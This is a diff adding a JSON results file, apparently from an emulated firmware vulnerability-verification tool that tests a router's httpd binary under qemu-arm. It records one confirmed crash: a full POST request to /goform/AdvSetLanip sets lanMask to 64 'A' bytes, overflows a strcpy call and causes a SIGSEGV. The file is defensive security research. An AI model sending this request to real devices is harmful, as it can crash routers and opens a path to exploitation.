@@ -1,0 +1,99 @@
+{
+  "counts": {
+    "crash": 1,
+    "no-crash": 0,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 1,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 1,
+  "positive": 1,
+  "control": {
+    "status": "no-crash",
+    "exit": null,
+    "signal": "",
+    "elapsed": 0.6,
+    "resp": "HTTP/1.0 302 Redirect\r\nServer: Http Server\r\n",
+    "resp_len": 44,
+    "runtime": "chroot+qemu-arm",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 19,
+      "function": "fromAdvSetLanip",
+      "address": "0x53014",
+      "endpoint": "/goform/AdvSetLanip",
+      "source": "sub_2BA8C",
+      "source_param": "lanMask",
+      "sink": "strcpy",
+      "sink_category": "bof",
+      "via": "v45",
+      "verdict": "dynamic_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "fromAdvSetLanip",
+            "sink": "strcpy",
+            "sink_category": "bof",
+            "param": "lanMask",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/AdvSetLanip",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "72",
+              "Connection": "close"
+            },
+            "body": "lanMask=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "lanMask 塞 64 字节 数据"
+          },
+          "result": {
+            "status": "crash",
+            "exit": -11,
+            "signal": "SIGSEGV",
+            "elapsed": 0.1,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": "webs: Listening for HTTP requests at address 192.168.0.1\n[nvshim] loaded\n[nvshim] loaded\n[nvshim] loaded\n[nvshim] loaded\n"
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "armel",
+    "runtime": "chroot+qemu-arm",
+    "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18",
+    "binary_sha256": "addecb1e2d5e7befe200b75d925c52d84f3d60db5f18c1071136648e0f70d388",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 5,
+    "timeout": 4.0,
+    "cmd": null,
+    "check": null,
+    "one_shot": false,
+    "retry_on_error": false,
+    "rootfs": "/home/vboxuser/ac15-rootfs",
+    "host": "192.168.0.1",
+    "bootstrap_path": "/main.html"
+  },
+  "generated_at": 1797924172.5463417,
+  "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18"
+}
